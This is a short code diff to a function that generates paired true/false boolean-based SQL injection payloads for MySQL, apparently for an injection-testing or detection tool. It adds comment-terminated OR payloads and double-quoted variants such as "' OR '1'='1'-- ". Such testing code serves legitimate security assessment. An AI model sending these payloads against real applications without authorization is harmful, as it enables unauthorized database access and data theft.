@@ -103,8 +103,16 @@ def _boolean_pairs(context: SqlParameterContext, dbms: str | None):
     if dbms == "mysql":
         if context.context in {"single_quoted_string", "unquoted_token"}:
             pairs.append(("mysql_or_boolean_pair", "' OR '1'='1", "' OR '1'='2"))
+            pairs.append(("mysql_or_boolean_comment_pair",
+                          "' OR '1'='1'-- ", "' OR '1'='2'-- "))
+        elif context.context == "double_quoted_string":
+            pairs.append(("mysql_or_boolean_pair", '" OR "1"="1', '" OR "1"="2'))
+            pairs.append(("mysql_or_boolean_comment_pair",
+                          '" OR "1"="1"-- ', '" OR "1"="2"-- '))
         else:
             pairs.append(("mysql_or_boolean_pair", " OR 1=1", " OR 1=2"))
+            pairs.append(("mysql_or_boolean_comment_pair",
+                          " OR 1=1-- ", " OR 1=2-- "))
         pairs.append(("mysql_hash_comment", " AND 1=1 #", " AND 1=2 #"))
         if context.context in {"single_quoted_string", "unquoted_token"}:
             pairs.append(("mysql_inline_scalar_subquery", "' AND (SELECT 1)=1", "' AND (SELECT 1)=2"))
